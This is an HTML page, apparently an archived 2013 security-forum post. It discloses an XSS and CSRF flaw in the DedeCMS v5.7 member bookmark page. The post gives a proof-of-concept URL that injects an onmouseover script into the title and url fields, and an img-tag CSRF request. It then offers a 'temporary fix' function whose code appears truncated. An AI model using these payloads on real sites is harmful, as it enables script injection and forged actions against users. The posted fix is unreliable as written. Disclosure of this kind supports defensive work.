@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>DEDECMS v5.7(2013-06-07) xss+csrf 0day</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>DEDECMS v5.7(2013-06-07) xss+csrf 0day</h1>
+
+<div class="meta">
+
+作者：changtool
+
+<br>
+
+发布时间：2013-07-11 20:39:13
+
+<br>
+
+浏览：4095
+
+&nbsp;&nbsp;
+
+评论：16
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">DEDECMS v5.7(2013-06-07) xss+csrf 0day</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-07-11 20:39:13</span>
+<span class="meta_comments"><a href="articles-23473.html#comments">16</a></span>
+                        <span class="meta_author"><a href="members-profile-3822.html" title="changtool" rel="author" class="article-meta-data"><i class="fa fa-user"></i>changtool</a></span>
+                        <span class="meta_eyes">4095</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">不知有人发过没有？有则删之，无则留之。。。<br>
+<br>
+书签管理存在xss+csrf<br>
+<br>
+<br>
+http://localhost/dedecms/member/flink_main.php<br>
+<br>
+<br>
+xss:http://localhost/dedecms/member/flink_main.php?dopost=addnew&amp;title=test' onmouseover=alert(1);'&amp;url=test' onmouseover=alert(1);'<br>
+<br>
+CSRF:&lt;img src="http://localhost/dedecms/member/flink_main.php?dopost=addnew&amp;title=test&amp;url=test"&gt;<br>
+临时修复方法：<br>
+<br>
+function GetLinkList(&amp;$dsql)<br>
+{<br>
+&nbsp; &nbsp; global $cfg_ml;<br>
+&nbsp; &nbsp; $dsql-&gt;SetQuery("SELECT * FROM `#@__member_flink` WHERE mid='".$cfg_ml-&gt;M_ID."' ORDER BY aid DESC");<br>
+&nbsp; &nbsp; $dsql-&gt;Execute();<br>
+&nbsp; &nbsp; $j=0;<br>
+&nbsp; &nbsp; while($row = $dsql-&gt;GetArray())<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$j++;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$line = "<br>
+&lt;div class='item flink'&gt;<br>
+&nbsp;&nbsp;&lt;div class='itemHead' &gt;<br>
+&nbsp; &nbsp; &lt;div class='fRight'&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&lt;span class='itemDigg'&gt;&lt;a href='#' /&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo $line;<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if($j==0)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "尚无任何链接";<br>
+&nbsp; &nbsp; }<br>
+}</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/38/22_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-3822.html"><span>changtool</span></a><span class="posts">122篇文章</span><span class="posts">1569篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
